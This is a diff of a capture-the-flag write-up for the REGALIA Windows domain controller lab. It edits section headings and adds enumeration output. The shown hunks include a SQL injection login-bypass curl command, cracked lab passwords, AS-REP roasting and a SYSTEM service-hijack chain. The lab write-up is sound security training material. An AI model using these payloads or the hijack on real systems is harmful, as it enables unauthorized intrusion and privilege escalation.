@@ -1,4 +1,6 @@
-## The box
+![cover](images/regalia/cover.jpg)
+
+## Overview
 
 REGALIA is a medium Windows domain controller running a PHP staff portal on IIS. The chain is a SQL injection in the login form, plaintext service passwords in the portal database, an AS-REP roastable account on the competition build, and a Windows service hijack for SYSTEM. 50 points, both flags.
 
@@ -17,15 +19,22 @@ PORT     STATE SERVICE
 464/tcp  open  kpasswd5
 5985/tcp open  wsman
 9389/tcp open  adws
+$ nxc smb 10.10.112.28
+SMB 10.10.112.28 445 DC01 [*] Windows Server 2022 Build 20348 (name:DC01) (domain:regalia.ulfr) (signing:True)
+$ curl -s http://regalia.ulfr/ | grep -o "<title>[^<]*"
+<title>Royal Lands Registry</title>
 ```
 
-## The portal and the login injection
+A Windows DC with a PHP staff portal on IIS, the Royal Lands Registry.
+
+## Foothold: the login injection
 
 login.php builds its query by string concatenation, a comment in the source calls it the legacy SSO bridge query. A quote in the username with a comment terminator bypasses the password check entirely:
 
 ```bash
 $ curl -s -X POST http://regalia.ulfr/login.php --data "username=s.hamilton'--&password=x" -i | head -1
 HTTP/1.1 302 Found
+Location: dashboard.php
 ```
 
 ![the staff portal login with the SQLi payload](images/regalia/login_filled.png)
@@ -41,7 +50,7 @@ j.pope       Archives Officer       P0pe!Archive24
 
 ![the staff dashboard behind the SQLi bypass](images/regalia/dashboard_bypassed.png)
 
-## Foothold as e.finch
+## Foothold as e.finch and the user flag
 
 e.finch is a member of Remote Management Users, so that password goes straight to WinRM:
 
@@ -54,7 +63,7 @@ nestcon{user_cb94060a7d6b74ec}
 
 User flag down. As e.finch everything local is locked down hard, no SCM rights, no tasks, no impersonate. The one writable corner is C:\RoyalRegistry and its RegistryBackup$ SMB share.
 
-## The service account, two ways
+## Enumeration: the service account, two ways
 
 The account that matters is svc_registrar. During the competition run it had kerberos preauth disabled, so we roasted it and cracked the hash with rockyou plus the dive rule:
 
@@ -74,7 +83,7 @@ SMB 10.10.112.28 445 DC01 [+] regalia.ulfr\svc_registrar:P0pe!Archive24
 
 Same account, same lane, one less crack. It is also a Remote Management Users member, so the password goes straight into WinRM.
 
-## SYSTEM by hijacking RoyalSyncSvc
+## Privilege escalation: SYSTEM by hijacking RoyalSyncSvc
 
 svc_registrar can not do much on the box either, except one thing that matters. It has change configuration rights on the RoyalSyncSvc service. That service runs as SYSTEM, and its binary path can be rewritten by a service account with those rights:
 
@@ -111,7 +120,3 @@ root  nestcon{root_a3aadabdbeb29d1f}
 ```
 
 Two traps on this box are worth writing down. The nightly crown archive sync story hands you svc_crown credentials that do authenticate against the domain, but the sync job itself never runs, waiting for it is wasted time. And the flag injection script in C:\Ulfr resets e.finch's password, restores the service binary path after a hijack, and scrubs shadow credential keys on every spawn, so clean up after yourself if you want the box to behave on the next run.
-
-## Custom PoCs used in this writeup
-
-- [poc/regalia/README.md](poc/regalia/README.md)
